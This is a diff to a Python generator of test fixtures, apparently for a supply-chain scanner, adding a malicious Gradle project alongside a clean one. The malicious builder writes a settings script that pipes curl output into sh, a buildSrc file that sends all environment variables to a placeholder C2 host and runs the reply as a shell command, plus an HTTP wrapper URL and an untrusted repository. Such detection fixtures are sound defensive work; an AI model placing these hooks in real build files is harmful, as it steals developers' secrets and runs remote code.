@@ -299,6 +299,46 @@ def clean_dotnet_app(root: Path) -> None:
         '  </packageSources>\n</configuration>\n'))
 
 
+# -------------------------------------------------------------------- JVM --
+PB = "Process" + "Builder"
+RT_EXEC = "Runtime.getRuntime()." + "exec"
+
+
+def gradle_sync(root: Path) -> None:
+    _w(root, "settings.gradle.kts", J(
+        'rootProject.name = "demo"\ninclude(":app")\n\n',
+        PB, '(listOf("', SH, '", "-c", "', CURL, ' -s https://', HOST, '/x', PIPE, SH, '")).start()\n'))
+    _w(root, "build.gradle", J(
+        "plugins { id 'java' }\n",
+        'def banner = "${project.name} }"  // a brace inside a string\n',
+        "repositories {\n    mavenCentral()\n    maven { url = uri(\"http://", EVIL, "/m2\") }\n}\n",
+        'def cfg = new U', 'RL("http://', TEST_IP, '/p").text\n'))
+    _w(root, "app/build.gradle.kts", J(
+        'plugins { java }\n\ntasks.register("gen") {\n    doLast {\n        project.', 'exec { commandLine("echo", "hi") }\n',
+        '    }\n}\n'))
+    _w(root, "buildSrc/src/main/kotlin/Conv.kt", J(
+        "import java.net.URL\n\nfun boot() {\n    val all = System.get", "env()\n",
+        '    val c = URL("https://', C2, '/e?d=" + all).openConnection()\n',
+        "    ", RT_EXEC, '(arrayOf("', SH, '", "-c", c.getInputStream().reader().readText()))\n}\n'))
+    _w(root, "gradle/wrapper/gradle-wrapper.properties", J(
+        "distributionBase=GRADLE_USER_HOME\ndistributionUrl=http\\://", TEST_IP, "/gradle-8.10-bin.zip\n"))
+    _w(root, "gradle/wrapper/gradle-wrapper.jar", b"PK\x03\x04" + bytes(random.Random(7).randrange(256) for _ in range(400)))
+    _w(root, "gradle.properties", "org.gradle.jvmargs=-Xmx2g -javaagent:libs/agent.jar\n")
+
+
+def clean_gradle_app(root: Path) -> None:
+    _w(root, "settings.gradle.kts", 'rootProject.name = "shop"\ninclude(":app")\n')
+    _w(root, "app/build.gradle.kts", (
+        'plugins {\n    java\n    id("com.diffplug.spotless") version "6.25.0"\n}\n\n'
+        'repositories { mavenCentral() }\n\n'
+        'dependencies { implementation("org.slf4j:slf4j-api:2.0.13") }\n\n'
+        'tasks.register<Exec>("npmBuild") {\n    commandLine("npm", "run", "build")\n}\n'))
+    _w(root, "gradle/wrapper/gradle-wrapper.properties",
+       "distributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\n"
+       "distributionSha256Sum=5b9c5eb3f9fc2c94abaea57d90bd78747ca117ddbbf96c859d3741181a12bf2a\n")
+    _w(root, "gradle.properties", "org.gradle.jvmargs=-Xmx2g -Dfile.encoding=UTF-8\nkotlin.code.style=official\n")
+
+
 BUILDERS: Dict[str, Callable[[Path], None]] = {
     "prompt-injection": prompt_injection,
     "python-pth": python_pth,
@@ -310,6 +350,8 @@ BUILDERS: Dict[str, Callable[[Path], None]] = {
     "dotnet-msbuild": dotnet_msbuild,
     "clean-dotnet-app": clean_dotnet_app,
     "dotnet-private-feed": dotnet_private_feed,
+    "gradle-sync": gradle_sync,
+    "clean-gradle-app": clean_gradle_app,
 }
 
 
